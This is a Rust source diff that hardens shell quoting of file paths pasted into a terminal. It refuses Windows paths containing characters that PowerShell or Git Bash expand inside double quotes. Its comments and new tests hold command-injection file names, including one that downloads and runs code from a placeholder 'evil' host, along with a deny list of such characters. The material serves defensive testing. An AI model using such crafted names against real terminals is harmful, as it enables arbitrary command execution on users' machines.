@@ -6,9 +6,13 @@
 //! - A path with a control character (C0, DEL, C1) or a Unicode format character (category Cf:
 //!   bidi overrides, zero-width spaces) is **rejected**, not escaped. No real filename has one,
 //!   and a path that renders as something other than what it is must not be one Enter away.
-//! - Windows: a path containing `"` is rejected (no quoting is right for cmd, PowerShell and a
-//!   POSIX shell at once, and Win32 forbids it anyway); one with whitespace or any shell
-//!   metacharacter of cmd, PowerShell or bash is wrapped in double quotes.
+//! - Windows: a path is rejected when it holds a character that is live inside double quotes
+//!   ([`WINDOWS_REFUSED`], SEC-71): `"`, `$` and the backtick (PowerShell and Git Bash expand
+//!   `$(...)`, `$var` and backticks inside double quotes, and NTFS allows `$` and backticks in a
+//!   name, e.g. `report$(iex(iwr evil)).pdf`), and the curly double quotes PowerShell also ends a
+//!   string on. No quoting is right for cmd, PowerShell and a POSIX shell at once. A path with
+//!   whitespace or another shell metacharacter of cmd, PowerShell or bash is wrapped in double
+//!   quotes, which keeps the characters that are left literal.
 //! - POSIX: one that needs it is wrapped in single quotes, an embedded `'` written `'\''`.
 //! - At most [`MAX_PATHS`] paths (truncated, not refused) and each at most [`MAX_PATH_UNITS`]
 //!   UTF-16 units (a longer one is skipped), joined by single spaces.
@@ -27,8 +31,8 @@ pub const MAX_PATH_UNITS: usize = 1024;
 /// Which shell quoting the inserted text uses.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum Quoting {
-    /// Double quotes, safe for cmd.exe, PowerShell and a POSIX shell for every path Windows
-    /// can name (C# parity).
+    /// Double quotes. A path with a character that is live inside them ([`WINDOWS_REFUSED`]) is
+    /// refused; the rest are literal in cmd.exe, PowerShell and a POSIX shell.
     Windows,
     /// Single quotes with `'\''` for an embedded quote.
     Posix,
@@ -48,6 +52,11 @@ const WINDOWS_META: &str = "&|<>^();,=!%$`'{}[]";
 /// still a POSIX shell, and the extra quoting costs nothing).
 const POSIX_META: &str = "&|<>^();,=!%$`'{}[]\"\\*?~#";
 
+/// Characters that are live inside double quotes in some shell a Windows pane may run (SEC-71):
+/// `"` ends the string everywhere, `$` and the backtick expand in PowerShell and Git Bash, and
+/// PowerShell also ends a double-quoted string on `“ ” „`. A path holding one is refused.
+pub const WINDOWS_REFUSED: [char; 6] = ['"', '$', '`', '\u{201C}', '\u{201D}', '\u{201E}'];
+
 fn rejected(path: &str) -> bool {
     path.is_empty() || utf16_len(path) > MAX_PATH_UNITS || path.chars().any(|c| c.is_control() || is_format_char(c))
 }
@@ -63,7 +72,7 @@ pub fn quote_path(path: &str, quoting: Quoting) -> Option<String> {
     }
     match quoting {
         Quoting::Windows => {
-            if path.contains('"') {
+            if path.contains(WINDOWS_REFUSED) {
                 return None;
             }
             Some(if needs_quoting(path, WINDOWS_META) { format!("\"{path}\"") } else { path.to_owned() })
@@ -119,9 +128,37 @@ mod tests {
 
     #[test]
     fn shell_metacharacters_force_quoting() {
-        for p in [r"C:\tmp\a&calc.txt", r"C:\tmp\a;b.txt", r"C:\tmp\a|b.txt", r"C:\tmp\(x).txt", r"C:\tmp\a$b.txt", r"C:\tmp\a`b.txt"] {
+        for p in [r"C:\tmp\a&calc.txt", r"C:\tmp\a;b.txt", r"C:\tmp\a|b.txt", r"C:\tmp\(x).txt", r"C:\tmp\a'b.txt", r"C:\tmp\a%b%.txt"] {
             assert_eq!(win(&[p]), format!("\"{p}\""), "{p}");
         }
+    }
+
+    #[test]
+    fn names_that_expand_inside_double_quotes_are_refused_on_windows() {
+        // SEC-71: legal NTFS names. PowerShell and Git Bash run `$(...)` and backticks inside
+        // double quotes, and PowerShell ends a double-quoted string on a curly quote.
+        for hostile in [
+            r"C:\Users\a\Downloads\report$(iex(iwr evil)).pdf",
+            r"C:\tmp\$env:USERPROFILE.txt",
+            r"C:\tmp\a`b.txt",
+            r"C:\tmp\`$(calc)`.txt",
+            r"C:\tmp\$(calc).txt",
+            "C:\\tmp\\a\u{201D}; calc; \u{201C}b.txt",
+            "C:\\tmp\\a\u{201E}b.txt",
+        ] {
+            assert_eq!(win(&[hostile]), "", "{hostile:?}");
+            assert_eq!(quote_path(hostile, Quoting::Windows), None, "{hostile:?}");
+        }
+        // Refused like any other: the good paths beside it still go.
+        assert_eq!(win(&[r"C:\ok.txt", r"C:\tmp\$(calc).txt", r"C:\ok2.txt"]), r"C:\ok.txt C:\ok2.txt");
+    }
+
+    #[test]
+    fn posix_quoting_keeps_dollar_and_backticks_literal() {
+        // Single quotes: nothing inside expands in a POSIX shell.
+        assert_eq!(posix(&["/tmp/report$(id).pdf"]), "'/tmp/report$(id).pdf'");
+        assert_eq!(posix(&["/tmp/a`id`b"]), "'/tmp/a`id`b'");
+        assert_eq!(posix(&["/tmp/it's $HOME"]), r"'/tmp/it'\''s $HOME'");
     }
 
     #[test]
